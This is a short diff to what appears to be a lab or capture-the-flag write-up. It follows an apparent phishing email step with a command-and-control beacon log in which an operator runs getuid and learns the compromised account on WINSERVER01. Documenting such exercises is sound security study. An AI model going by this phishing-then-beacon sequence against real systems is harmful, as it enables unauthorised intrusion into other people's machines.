@@ -199,3 +199,15 @@ Dec 27 17:42:58 localhost sendEmail[58652]: Email was sent successfully!
 Ill send the email
 
 ![](Pasted%20image%2020261227174339.png)
+
+Then i get a beacon
+
+```python
+[27/12 17:44:22] ethan [38943cf5] beacon > getuid
+[27/12 17:44:22] [*] Task: get username of current token
+[27/12 17:44:26] [*] Agent called server, sent [12 bytes]
+[27/12 17:44:26] [+] You are 'WINSERVER01\alfonso'
+
++--- Task [38943cf5] closed ----------------------------------------------------------+
+```
+
